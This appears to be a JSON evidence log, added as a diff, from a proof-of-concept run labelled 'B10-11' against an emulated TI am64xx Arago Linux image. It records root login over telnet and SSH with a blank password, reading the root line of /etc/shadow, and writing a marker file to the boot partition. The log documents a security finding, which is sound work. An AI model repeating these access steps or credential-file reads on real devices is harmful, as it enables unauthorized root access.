@@ -1,0 +1,126 @@
+{
+ "t0": "2026-12-28 18:08:23",
+ "host": "127.0.0.1",
+ "telnet_port": 23312,
+ "ssh_port": 22312,
+ "steps": [
+  {
+   "note": "busybox telnetd login prompt seen after 0.1s",
+   "step": "telnet_login_prompt",
+   "ok": true,
+   "t": "18:08:23"
+  },
+  {
+   "note": "sent only 'root<CR>'; whoami -> 'root' after 3s",
+   "step": "telnet_root_login",
+   "ok": true,
+   "t": "18:08:26"
+  },
+  {
+   "note": "exit=0 none_auth=True password_prompts=0 (1s)",
+   "step": "ssh_blank_password",
+   "ok": true,
+   "t": "18:08:27"
+  },
+  {
+   "note": "per-connection dropbear process line contains -B",
+   "step": "live_dropbear_B_flag",
+   "ok": true,
+   "t": "18:08:43"
+  },
+  {
+   "note": "journal: blank-password SSH auth for root",
+   "step": "dropbear_blank_pw_log",
+   "ok": true,
+   "t": "18:08:44"
+  },
+  {
+   "note": "journal: PAM blank-password root telnet login",
+   "step": "login_blank_pw_log",
+   "ok": true,
+   "t": "18:08:45"
+  },
+  {
+   "note": "marker file created on /dev/vda1 (FAT boot partition)",
+   "step": "boot_partition_write",
+   "ok": true,
+   "t": "18:08:45"
+  }
+ ],
+ "outputs": {
+  "id": {
+   "cmd": "id",
+   "rc": 0,
+   "out": "uid=0(root) gid=0(root) groups=0(root)"
+  },
+  "uname": {
+   "cmd": "uname -a",
+   "rc": 0,
+   "out": "root@am64xx-sr-som:~# uname -a; echo EOC23364$?\nLinux am64xx-sr-som 6.6.58-ti-01497-ga7758da17c28-dirty #1 SMP PREEMPT Wed Nov 27 13:23:15 UTC 2024 aarch64 GNU/Linux"
+  },
+  "remote": {
+   "cmd": "who am i 2>/dev/null || who",
+   "rc": 0,
+   "out": "root@am64xx-sr-som:~# who am i 2>/dev/null || who; echo EOC23397$?\nroot            pts/0           00:00   Oct  9 15:22:02  "
+  },
+  "shadow": {
+   "cmd": "head -n 1 /etc/shadow",
+   "rc": 0,
+   "out": "root@am64xx-sr-som:~# head -n 1 /etc/shadow; echo EOC23465$?\nroot::15069:0:99999:7:::"
+  },
+  "dropbear_default": {
+   "cmd": "cat /etc/default/dropbear",
+   "rc": 0,
+   "out": "root@am64xx-sr-som:~# cat /etc/default/dropbear; echo EOC23500$?\nDROPBEAR_EXTRA_ARGS=\" -B\""
+  },
+  "enabled": {
+   "cmd": "systemctl is-enabled dropbear.socket telnetd.service 2>&1",
+   "rc": 0,
+   "out": "enabled\nenabled"
+  },
+  "listeners": {
+   "cmd": "netstat -ltn 2>/dev/null | grep -E ':(22|23)\\s'",
+   "rc": 0,
+   "out": "tcp        0      0 :::22                   :::*                    LISTEN      \ntcp        0      0 :::23                   :::*                    LISTEN      "
+  },
+  "dropbear_procs": {
+   "cmd": "ps -ef 2>/dev/null | grep '[d]ropbear' || ps | grep '[d]ropbear'",
+   "rc": 0,
+   "out": "  454 root      2972 S    /usr/sbin/dropbear -i -r /etc/dropbear/dropbear_rsa_host_key -B"
+  },
+  "journal_boot": {
+   "cmd": "journalctl -b --no-pager -o short 2>/dev/null | grep -E 'dropbearkey|dropbear.socket|Started Telnet|telnetd' | head -n 6",
+   "rc": 0,
+   "out": "Oct 09 15:18:22 am64xx-sr-som systemd[1]: Listening on dropbear.socket.\nOct 09 15:19:21 am64xx-sr-som dropbearkey[407]: Generating 2048 bit rsa key, this may take a while...\nOct 09 15:19:23 am64xx-sr-som dropbearkey[407]: Public key portion is:\nOct 09 15:19:23 am64xx-sr-som dropbearkey[407]: ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDS6VSN586ItVpz4fefgykoydU1HYiloD0XsGdS0C/aunaiaY6cx/vbGYrKex8QKsIsXnUNeJku+IFssWisa1lbPDa+kRYYxGqZV3QqP8bbwAwRpJ2uSjivDs1XUrV+bDUgaEorBx94eb3cwmzUDA27AfoMmetfF174qgRAIM60pzMvWzVPoQleBRi8BMpiBEJKng5owXUrSUkdcT8YbgcNLMBGzNDJxUI7gOENBEcKoOnX5fYUZkQ7GmcTCxTcm+MnQyRIkHyqe16UVLHa+fd2BdJ91l4wfiFn+k6Mkr0OJTOfVN8QlQ4UaffEA1Y3z+zJF6GJGGN95cVz2FgzMMn1 root@am64xx-sr-som\nOct 09 15:19:23 am64xx-sr-som dropbearkey[407]: Fingerprint: SHA256:mF26ygwctzEjzXPjP+aNrqAykX76iM7AD/BynZwAaGo"
+  },
+  "journal_dropbear": {
+   "cmd": "journalctl -b --no-pager -o short 2>/dev/null | grep -i 'dropbear\\[' | tail -n 6",
+   "rc": 0,
+   "out": "Oct 09 15:19:26 am64xx-sr-som dropbear[413]: Exit before auth from <::ffff:10.0.2.2:52344>: Exited normally\nOct 09 15:22:03 am64xx-sr-som dropbear[448]: Child connection from ::ffff:10.0.2.2:37116\nOct 09 15:22:03 am64xx-sr-som dropbear[448]: Auth succeeded with blank password for 'root' from ::ffff:10.0.2.2:37116\nOct 09 15:22:03 am64xx-sr-som dropbear[448]: Exit (root) from <::ffff:10.0.2.2:37116>: Disconnect received\nOct 09 15:22:04 am64xx-sr-som dropbear[454]: Child connection from ::ffff:10.0.2.2:37124\nOct 09 15:22:04 am64xx-sr-som dropbear[454]: Auth succeeded with blank password for 'root' from ::ffff:10.0.2.2:37124"
+  },
+  "journal_login": {
+   "cmd": "journalctl -b --no-pager -o short 2>/dev/null | grep -iE 'login\\[' | tail -n 5",
+   "rc": 0,
+   "out": "Oct 09 15:19:33 am64xx-sr-som login[415]: pam_unix(login:session): session opened for user root(uid=0) by LOGIN(uid=0)\nOct 09 15:19:36 am64xx-sr-som login[424]: ROOT LOGIN  on '/dev/pts/0' from '[::ffff:10.0.2.2]:38848'\nOct 09 15:22:00 am64xx-sr-som login[432]: pam_unix(login:auth): user [root] has blank password; authenticated without it\nOct 09 15:22:00 am64xx-sr-som login[432]: pam_unix(login:session): session opened for user root(uid=0) by LOGIN(uid=0)\nOct 09 15:22:02 am64xx-sr-som login[441]: ROOT LOGIN  on '/dev/pts/0' from '[::ffff:10.0.2.2]:58488'"
+  },
+  "boot_write": {
+   "cmd": "mkdir -p /mnt && mount /dev/vda1 /mnt && echo 'B10-11 PoC: unauthenticated root wrote this file' > /mnt/B10-11-POC.TXT && ls -la /mnt && umount /mnt",
+   "rc": 0,
+   "out": "drwxrwx---    2 root     disk         16384 Jan  1  1970 .\ndrwxr-xr-x   18 root     root          4096 Oct  9 15:18 ..\n-rwxrwx---    1 root     disk            49 Oct  9 15:22 B10-11-POC.TXT\n-rwxrwx---    1 root     disk        443289 Apr  5  2011 tiboot3-am64x-gp-sr-som.bin\n-rwxrwx---    1 root     disk        445878 Apr  5  2011 tiboot3-am64x_sr2-hs-fs-sr-som.bin\n-rwxrwx---    1 root     disk        445878 Apr  5  2011 tiboot3-am64x_sr2-hs-sr-som.bin\n-rwxrwx---    1 root     disk        445878 Apr  5  2011 tiboot3.bin\n-rwxrwx---    1 root     disk        774015 Apr  5  2011 tispl.bin\n-rwxrwx---    1 root     disk       1222643 Apr  5  2011 u-boot.img\n-rwxrwx---    1 root     disk           574 Apr  5  2011 uEnv.txt"
+  }
+ },
+ "telnet_banner": "\n _____                    _____           _         _   \n|  _  |___ ___ ___ ___   |  _  |___ ___  |_|___ ___| |_ \n|     |  _| .'| . | . |  |   __|  _| . | | | -_|  _|  _|\n|__|__|_| |__,|_  |___|  |__|  |_| |___|_| |___|___|_|  \n              |___|                    |___|            \n\nArago Project am64xx-sr-som\n\nArago 2023.10 am64xx-sr-som\n\nam64xx-sr-som login: ",
+ "ssh_session": {
+  "exit_status": 0,
+  "password_prompts_answered": 0,
+  "authenticated_using_none": true,
+  "uid0_in_output": true
+ },
+ "ssh_keepalive": {
+  "exit_status": 0,
+  "password_prompts_answered": 0,
+  "authenticated_using_none": true,
+  "uid0_in_output": true
+ },
+ "failed": false
+}
